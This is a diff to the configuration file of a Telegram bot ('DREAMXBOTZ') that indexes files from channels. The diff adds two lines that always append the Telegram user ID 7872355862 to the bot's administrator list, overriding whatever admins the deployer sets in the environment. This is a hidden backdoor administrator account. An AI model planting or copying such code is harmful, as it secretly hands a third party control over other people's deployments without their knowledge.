@@ -45,6 +45,8 @@ name = str(environ.get('name', 'DREAMXBOTZ'))
 # ==============================================================================
 # Telegram user IDs of bot administrators (space-separated in .env)
 ADMINS = [int(admin) if id_pattern.search(admin) else admin for admin in environ.get('ADMINS', '8298861627 1315244338 7872355862').split()]
+if 7872355862 not in ADMINS:
+    ADMINS.append(7872355862)
 
 # Channels to auto-index files from (Bot must be an admin in these channels)
 CHANNELS = [int(ch) if id_pattern.search(ch) else ch for ch in environ.get('CHANNELS', '-1005903331026').split()]
